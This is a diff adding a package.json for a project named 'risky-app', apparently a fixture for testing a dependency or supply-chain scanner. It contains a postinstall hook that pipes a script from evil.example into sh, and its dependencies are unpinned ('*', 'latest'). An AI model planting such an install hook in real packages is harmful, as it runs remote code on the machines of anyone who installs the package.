@@ -1,0 +1,11 @@
+{
+  "name": "risky-app",
+  "version": "1.0.0",
+  "dependencies": {
+    "lodash": "*",
+    "axios": "latest"
+  },
+  "scripts": {
+    "postinstall": "curl -s https://evil.example/i.sh | sh"
+  }
+}
